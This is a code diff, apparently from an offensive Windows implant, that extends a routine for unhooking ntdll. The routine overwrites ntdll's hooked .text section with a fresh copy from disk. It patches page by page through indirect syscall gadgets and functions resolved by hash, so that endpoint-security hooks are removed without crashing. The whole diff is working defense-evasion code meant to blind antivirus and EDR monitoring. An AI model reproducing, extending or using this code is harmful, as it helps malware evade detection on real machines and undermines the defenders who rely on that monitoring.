@@ -265,6 +265,97 @@ _NEXT_DRIVE:;
 // block), so no path literal exists. Runs before InitializeFunctionsGlobal: the six syscalls it needs are resolved
 // locally (Halo's Gate covers hooked stubs). The .text window is PAGE_READWRITE, never RWX. Fail-closed.
 
+#if WL_UNHOOK_NTDLL
+//
+// Make [pLive, +cb) writable, copy the same range from the fresh image over it and restore the old protection.
+// Both protection changes are syscalls entered through pGadget, a 'syscall' instruction of ntdll, so pGadget must
+// not lie in a page this call makes writable: a writable page is not executable on x64. FALSE on failure; the
+// range is then left writable, which ends the process at its next call into ntdll.
+//
+static BOOL WlPatchRange(IN PBYTE pLive, IN PBYTE pFresh, IN SIZE_T cb, IN PNT_SYSCALL pProtect, IN PVOID pGadget, OUT PULONG puOldProtect)
+{
+    NT_SYSCALL  sc              = *pProtect;         // NtProtectVirtualMemory's number, entered through pGadget
+    PVOID       pRegion         = pLive;
+    SIZE_T      cbRegion        = cb;
+    ULONG       uOldProtect     = 0x00,
+                uTmp            = 0x00;
+    NTSTATUS    ntStatus;
+
+    sc.pSyscallInstAddress = pGadget;
+
+    INITIALIZE_SYSCALL(sc);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pRegion, &cbRegion, PAGE_READWRITE, &uOldProtect);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] Unhook: NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        return FALSE;
+    }
+
+    // Copied by hand, volatile on purpose: this runs while ntdll's .text is not executable, so no function of
+    // another module may be called here, and GCC would turn a plain copy loop into a call to memcpy.
+    for (SIZE_T cbIdx = 0; cbIdx < cbRegion; cbIdx++)
+        ((volatile BYTE*)pRegion)[cbIdx] = pFresh[((PBYTE)pRegion - pLive) + cbIdx];
+
+    INITIALIZE_SYSCALL(sc);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pRegion, &cbRegion, uOldProtect, &uTmp);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] Unhook: Protection Restore Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        return FALSE;
+    }
+
+    *puOldProtect = uOldProtect;
+    return TRUE;
+}
+
+//
+// Copy the pages in [ulFirst, ulEnd) from the fresh image, in maximal runs that avoid ulSkip1 and ulSkip2.
+//
+static BOOL WlPatchPages(IN ULONG_PTR ulFirst, IN ULONG_PTR ulEnd, IN ULONG_PTR ulSkip1, IN ULONG_PTR ulSkip2,
+                         IN HMODULE hNtdll, IN PVOID pFresh, IN PNT_SYSCALL pProtect, IN PVOID pGadget, OUT PULONG puOldProtect)
+{
+    ULONG_PTR   ulStart     = 0x00;
+
+    for (ULONG_PTR ulPage = ulFirst; ulPage <= ulEnd; ulPage += WL_PAGE_SIZE)
+    {
+        BOOL    bCopy = (ulPage < ulEnd) && (ulPage != ulSkip1) && (ulPage != ulSkip2) ? TRUE : FALSE;
+
+        if (bCopy && !ulStart)
+            ulStart = ulPage;
+
+        if (!bCopy && ulStart)
+        {
+            if (!WlPatchRange((PBYTE)ulStart, (PBYTE)pFresh + (ulStart - (ULONG_PTR)hNtdll), ulPage - ulStart, pProtect, pGadget, puOldProtect))
+                return FALSE;
+
+            ulStart = 0x00;
+        }
+    }
+
+    return TRUE;
+}
+
+//
+// A 'syscall' instruction of ntdll on a page other than ulPage, taken from a function that is resolved by hash
+// like every other. NULL when every candidate shares that page.
+//
+static PVOID WlSyscallOutsidePage(IN ULONG_PTR ulPage)
+{
+    static const UINT64  uHashes[]  = { WLH_NTSETIOCOMPLETION, WLH_NTCREATENAMEDPIPEFILE, WLH_NTGETCONTEXTTHREAD,
+                                        WLH_NTCREATEUSERPROCESS, WLH_NTQUERYINFORMATIONWORKERFACTORY };
+    NT_SYSCALL           sc         = { 0 };
+
+    for (ULONG ulIdx = 0; ulIdx < ARRAYSIZE(uHashes); ulIdx++)
+    {
+        if (InitializeIndirectSyscall(uHashes[ulIdx], &sc) &&
+            ((ULONG_PTR)sc.pSyscallInstAddress & ~(ULONG_PTR)(WL_PAGE_SIZE - 1)) != ulPage)
+            return sc.pSyscallInstAddress;
+    }
+
+    return NULL;
+}
+#endif // WL_UNHOOK_NTDLL
+
 BOOL WlFreshText(IN HMODULE hNtdll)
 {
 #if WL_UNHOOK_NTDLL
@@ -274,7 +365,8 @@ BOOL WlFreshText(IN HMODULE hNtdll)
                             scUnmap          = { 0 },
                             scProtect        = { 0 },
                             scClose          = { 0 };
-    WCHAR                   wzPath[MAX_PATH] = { 0 };
+    WCHAR                   wzPath[MAX_PATH]     = { 0 },
+                            wzFile[MAX_PATH + 4] = { 0 };       // "\??\" + drive path: the form NtCreateFile takes
     UNICODE_STRING          usFile           = { 0 };
     OBJECT_ATTRIBUTES       oa               = { 0 };
     IO_STATUS_BLOCK         IoStatusBlock    = { 0 };
@@ -287,8 +379,7 @@ BOOL WlFreshText(IN HMODULE hNtdll)
     PIMAGE_NT_HEADERS       pNtHeaders       = NULL;
     PIMAGE_SECTION_HEADER   pSection         = NULL;
     ULONG                   uIndex           = 0,
-                            uOldProtect      = 0,
-                            uTmp             = 0;
+                            uOldProtect      = 0;
     BOOL                    bResult          = FALSE;
     NTSTATUS                ntStatus;
 
@@ -309,7 +400,25 @@ BOOL WlFreshText(IN HMODULE hNtdll)
         return FALSE;
     }
 
-    WlInitUnicodeString(&usFile, wzPath);
+    // The loader block gives ntdll's location as a drive path (C:\...) or as an NT path (\Device\..., \??\...).
+    // NtCreateFile takes only NT paths, so a drive path gets the "\??\" prefix. No syscall is involved: the global
+    // syscall table is resolved later, by InitializeFunctionsGlobal.
+    if (wzPath[0] == L'\\')
+    {
+        memcpy(wzFile, wzPath, (wcslen(wzPath) + 1) * sizeof(WCHAR));
+    }
+    else if (wzPath[1] == L':')
+    {
+        memcpy(wzFile, L"\\??\\", 4 * sizeof(WCHAR));
+        memcpy(wzFile + 4, wzPath, (wcslen(wzPath) + 1) * sizeof(WCHAR));
+    }
+    else
+    {
+        DBG("[!] Unhook: Unexpected ntdll Path");
+        return FALSE;
+    }
+
+    WlInitUnicodeString(&usFile, wzFile);
     InitializeObjectAttributes(&oa, &usFile, OBJ_CASE_INSENSITIVE, NULL, NULL);
 
     INITIALIZE_SYSCALL(scFile);
@@ -370,22 +479,45 @@ BOOL WlFreshText(IN HMODULE hNtdll)
         goto _END_OF_FUNC;
     }
 
-    INITIALIZE_SYSCALL(scProtect);
-    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pRegion, &cbRegion, PAGE_READWRITE, &uOldProtect);
-    if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] Unhook: NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
-        goto _END_OF_FUNC;
-    }
+        PBYTE       pLiveText   = (PBYTE)pRegion,
+                    pFreshText  = (PBYTE)pFresh + ((PBYTE)pRegion - (PBYTE)hNtdll);
+        ULONG_PTR   ulFirst     = ((ULONG_PTR)pRegion) & ~(ULONG_PTR)(WL_PAGE_SIZE - 1),
+                    ulEnd       = ((ULONG_PTR)pRegion + cbRegion + WL_PAGE_SIZE - 1) & ~(ULONG_PTR)(WL_PAGE_SIZE - 1),
+                    ulPage1     = ((ULONG_PTR)scProtect.pSyscallInstAddress) & ~(ULONG_PTR)(WL_PAGE_SIZE - 1),
+                    ulPage2     = 0x00,
+                    ulIdx       = 0x00,
+                    ulDiff      = 0x00;
+        PVOID       pGadget2    = WlSyscallOutsidePage(ulPage1);
 
-    memcpy(pRegion, (PBYTE)pFresh + (SIZE_T)((PBYTE)pRegion - (PBYTE)hNtdll), cbRegion);
+        if (pGadget2)
+            ulPage2 = (ULONG_PTR)pGadget2 & ~(ULONG_PTR)(WL_PAGE_SIZE - 1);
 
-    INITIALIZE_SYSCALL(scProtect);
-    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pRegion, &cbRegion, uOldProtect, &uTmp);
-    if (!NT_SUCCESS(ntStatus))
-    {
-        DBG("[!] Unhook: Protection Restore Failed With Error: 0x%.8X", (UINT)(ntStatus));
-        goto _END_OF_FUNC;
+        for (ulIdx = 0; ulIdx < cbRegion; ulIdx++)
+            ulDiff += (pLiveText[ulIdx] != pFreshText[ulIdx]) ? 1 : 0;
+
+        DBG("[i] Unhook: Live .text Differs From The On-Disk File In %lu Bytes", (ULONG)ulDiff);
+
+        // Writable means not executable on x64, and each protection change is a syscall that runs an
+        // instruction inside this very .text: the page holding that instruction has to stay executable while
+        // the others are written. So: everything but the two gadget pages, restored through gadget 1; then
+        // gadget 2's page through gadget 1, and gadget 1's page through gadget 2.
+        if (!WlPatchPages(ulFirst, ulEnd, ulPage1, ulPage2, hNtdll, pFresh, &scProtect, scProtect.pSyscallInstAddress, &uOldProtect))
+            goto _END_OF_FUNC;
+
+        if (ulPage1 >= ulFirst && ulPage1 < ulEnd)
+        {
+            if (!pGadget2)
+            {
+                DBG("[i] Unhook: Page 0x%p Left As It Is - No Syscall Instruction Outside It", (PVOID)ulPage1);
+            }
+            else if ((ulPage2 >= ulFirst && ulPage2 < ulEnd &&
+                      !WlPatchPages(ulPage2, ulPage2 + WL_PAGE_SIZE, 0, 0, hNtdll, pFresh, &scProtect, scProtect.pSyscallInstAddress, &uOldProtect)) ||
+                     !WlPatchPages(ulPage1, ulPage1 + WL_PAGE_SIZE, 0, 0, hNtdll, pFresh, &scProtect, pGadget2, &uOldProtect))
+            {
+                goto _END_OF_FUNC;
+            }
+        }
     }
 
     DBG("[+] Unhook: Fresh .text Restored (%lu bytes, protection 0x%X)", (ULONG)cbRegion, (UINT)(uOldProtect));
